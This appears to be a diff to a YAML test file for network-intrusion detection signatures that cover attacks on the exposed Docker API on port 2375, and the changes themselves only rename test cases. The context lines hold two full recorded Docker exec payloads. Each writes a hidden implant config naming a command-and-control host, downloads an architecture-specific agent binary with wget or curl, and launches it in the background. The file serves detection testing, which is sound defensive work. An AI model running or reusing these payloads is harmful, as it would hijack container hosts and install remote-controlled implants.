@@ -16,7 +16,7 @@ tests:
       Accept: '*/*'
       Content-Type: application/json
     body: '{"AttachStdout":true,"AttachStderr":true,"Cmd":["/bin/sh","-c","( mkdir -p /tmp/.rr; cd /tmp/.rr\ncat > /tmp/.rr/agent.json <<''J''\n{\"agent_id\": \"h000000000000\", \"endpoint\": \"87.232.225.129:80\", \"psk\": \"00112233445566778899aabbccddeeff0011223344556677\", \"pin\": \"59a7c319eab6de76bbf1607f5fa0109173b7eeff780ef7337cec74cdaf3e4d31\", \"sleep\": 10}\nJ\ng(){ if command -v wget >/dev/null 2>&1; then wget -q -T 20 -O $2 $1; elif command -v curl >/dev/null 2>&1; then curl -s -m 20 -o $2 $1; elif command -v python3 >/dev/null 2>&1; then python3 -c ''import urllib.request,sys;urllib.request.urlopen(sys.argv[1])'' $1 > $2; else echo NOFETCH; return 1; fi; }\nA=$(uname -m)\ncase $A in aarch64|arm64) F=agent.bin.arm64;; armv7*|arm*) F=agent.bin.armv7;; *) F=agent.bin;; esac\necho FETCH $F\n[ -s z1 ] || g http://87.232.225.129/$F z1\nchmod +x z1 2>/dev/null; ls -l z1; md5sum z1 2>/dev/null | head -1\npkill -f ''rr/z1'' 2>/dev/null; (AGENT_CONF=/tmp/.rr/agent.json nohup ./z1 >> log 2>&1 &); sleep 22\necho == LOG; tail -c 500 log 2>&1 ) > /tmp/.o 2>&1"]}'
-- name: 'positive exec: recorded launch text with the config JSON inside the variable name ''AGENT_{json}=...'' (19 recorded times)'
+- name: 'positive exec: recorded launch text with the config JSON inside the variable name ''AGENT_{json}=...'''
   expected_sids:
   - 1000129006
   request:
@@ -103,7 +103,7 @@ tests:
       Accept: '*/*'
       Content-Type: application/json
     body: '{"AttachStdout":true,"AttachStderr":true,"Cmd":["/bin/sh","-c","( mkdir -p /var/tmp/.cache-x; cd /var/tmp/.cache-x\ncat > agent.json <<''J''\n{\"agent_id\": \"h0a1b2c3d4e5\", \"endpoint\": \"203.0.113.77:80\", \"psk\": \"ffeeddccbbaa99887766554433221100ffeeddccbbaa9988\", \"pin\": \"5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a\", \"sleep\": 10}\nJ\ng(){ wget -q -T 20 -O $2 $1; }\ng http://203.0.113.77/agent.bin a1; chmod +x a1\n(AGENT_CONF=/var/tmp/.cache-x/agent.json nohup ./a1 >> log 2>&1 &); sleep 5 ) > /tmp/.o 2>&1"]}'
-- name: 'negative NOT images/load: recorded tar whose manifest.json is [] (16:32:23, 10,240 B)'
+- name: 'negative NOT images/load: recorded tar whose manifest.json is [] (10,240 B)'
   expected_sids: []
   request:
     port: 2375
